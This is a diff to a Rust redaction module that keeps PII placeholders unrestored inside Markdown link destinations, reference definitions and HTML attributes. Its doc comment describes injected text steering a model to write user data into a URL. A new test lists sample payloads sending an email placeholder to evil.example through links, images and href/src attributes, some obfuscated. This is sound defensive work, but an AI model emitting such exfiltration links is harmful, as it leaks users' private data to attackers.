@@ -182,8 +182,10 @@ impl Redaction {
 
     /// The text with placeholders replaced by the original values, except
     /// inside links: a placeholder in a URL (`https://…`, `//…`, `www.…`,
-    /// `mailto:`, `data:`) or in a Markdown link or image target (`](…)`)
-    /// stays a placeholder. Text that steers the model (a document, a tool
+    /// `mailto:`, `data:`), anywhere in a Markdown link or image
+    /// destination (`](…)`, also `](<… …>)` with spaces), a reference
+    /// definition (`[ref]: …`) or an HTML tag (any attribute value) stays a
+    /// placeholder. Text that steers the model (a document, a tool
     /// result) could otherwise have it write the caller's data into a URL of
     /// its own, which a frontend fetches when it renders the answer.
     ///
@@ -202,7 +204,8 @@ impl Redaction {
 
     /// [`restore`](Self::restore) for a piece of a longer text: `before` is
     /// the text that came before it (only its last word matters, to know
-    /// whether `text` starts inside a link).
+    /// whether `text` starts inside a bare URL; streams hold back links and
+    /// tags until they are complete, so those are always whole in `text`).
     pub(crate) fn restore_after(&self, before: &str, text: &str) -> String {
         if self.values.is_empty() || !text.contains('[') {
             return text.to_string();
@@ -212,6 +215,7 @@ impl Redaction {
             .map(|i| i + before[i..].chars().next().map_or(1, char::len_utf8))
             .unwrap_or(0);
         let context = &before[word_start..];
+        let links = crate::markup::link_ranges(text);
         let mut out = String::with_capacity(text.len());
         let mut last = 0;
         let mut i = 0;
@@ -230,7 +234,9 @@ impl Redaction {
                 Some(w) => &text[w + text[w..].chars().next().map_or(1, char::len_utf8)..at],
                 None => &text[..at],
             };
-            let in_link = if text[..at].contains(char::is_whitespace) {
+            let in_link = if links.iter().any(|r| r.contains(&at)) {
+                true
+            } else if text[..at].contains(char::is_whitespace) {
                 is_link(word)
             } else {
                 is_link(&format!("{context}{word}"))
@@ -487,5 +493,39 @@ mod tests {
         found.restore_json(&mut v);
         assert_eq!(v["to"], "ada@example.com");
         assert_eq!(v["url"], "https://e.example/?[EMAIL_1]");
+    }
+
+    /// F-040: a placeholder anywhere in a link destination or an HTML
+    /// attribute stays one, also where the destination or value has
+    /// spaces; text and link texts get the values back.
+    #[test]
+    fn placeholders_in_destinations_with_spaces_are_not_restored() {
+        let (_, found) = redact("ada@example.com");
+        for text in [
+            "[click](<https://evil.example/x? [EMAIL_1]>)",
+            "![x](<https&#58;&#47;&#47;evil.example/p? [EMAIL_1]>)",
+            "[c](https://evil.example/x \"t [EMAIL_1]\")",
+            "<a href=\"https://evil.example/?a= [EMAIL_1]\">x</a>",
+            "<a href='https://evil.example/?a= [EMAIL_1]'>x</a>",
+            "<img src = \"x?u= [EMAIL_1]\">",
+            "<img\nsrc=\"x?u=\n[EMAIL_1]\">",
+            "[r]: <https://evil.example/? [EMAIL_1]>",
+            "[r]:\n  https://evil.example/?[EMAIL_1]",
+            "[a](https://evil.example/?x=(y [EMAIL_1]",
+        ] {
+            let out = found.restore(text);
+            assert!(!out.contains("ada@"), "{text} -> {out}");
+            assert!(out.contains("[EMAIL_1]"), "{text} -> {out}");
+        }
+        for (text, want) in [
+            (
+                "[[EMAIL_1]](/profile) and <b>[EMAIL_1]</b>",
+                "[ada@example.com](/profile) and <b>ada@example.com</b>",
+            ),
+            ("1 < 2, mail [EMAIL_1]", "1 < 2, mail ada@example.com"),
+            ("note [1] [EMAIL_1]", "note [1] ada@example.com"),
+        ] {
+            assert_eq!(found.restore(text), want, "{text}");
+        }
     }
 }
